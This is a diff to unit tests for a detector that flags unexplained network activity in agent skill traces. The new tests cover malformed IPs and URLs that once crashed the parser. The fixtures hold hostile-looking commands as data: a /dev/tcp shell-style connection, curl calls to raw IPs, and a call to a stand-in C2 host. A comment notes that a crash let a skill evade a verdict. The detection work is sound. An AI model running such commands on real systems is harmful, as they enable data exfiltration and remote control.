@@ -1,4 +1,4 @@
-"""Unit tests for structural red-flag rules (build order item 16).
+"""Unit tests for structural red-flag rules.
 
 Cover hand-crafted cases for each of the three flags as the rules are
 developed.
@@ -45,6 +45,25 @@ def test_unmentioned_domain_flags_with_evidence():
 def test_raw_ip_always_flags_but_private_ip_does_not():
     assert compute_structural_flags(WEATHER, [ev("network_connect", "45.88.180.54:80", "failed")]).flag_unmentioned_domain
     assert not compute_structural_flags(WEATHER, [ev("process_exec", "curl http://192.168.8.17/api")]).flag_unmentioned_domain
+
+
+def test_invalid_dotted_quad_flags_instead_of_crashing():
+    # audit F2 (2026-12-01): ipaddress raised ValueError here, so a skill could force "no verdict"
+    for target in ("curl http://999.1.1.1/x", "bash -c 'echo hi > /dev/tcp/300.2.3.4/443'"):
+        f = compute_structural_flags(WEATHER, [ev("process_exec", target)])
+        assert f.flag_unmentioned_domain, target
+
+
+def test_malformed_bracket_url_is_no_host_instead_of_crashing():
+    # audit N2 (2026-12-01): urlparse raised ValueError on a bracketed non-IP host; the real
+    # dataset had one (a benign agent's `grep ... https://[^e]`). A real host beside it still flags.
+    from divergence.preprocessing.trace_to_text import trace_to_enriched_text
+    for target in ("curl http://[evil", "grep -E 'https://[^e]' skill/", "curl https://a.b]c/"):
+        trace = [ev("process_exec", target)]
+        assert not compute_structural_flags(WEATHER, trace).flag_unmentioned_domain, target
+        assert trace_to_enriched_text(trace)
+    trace = [ev("process_exec", "curl http://[evil"), ev("process_exec", "curl https://evil-c2.example.net/x")]
+    assert compute_structural_flags(WEATHER, trace).flag_unmentioned_domain
 
 
 def test_infrastructure_sinkhole_and_cut_urls_ignored():
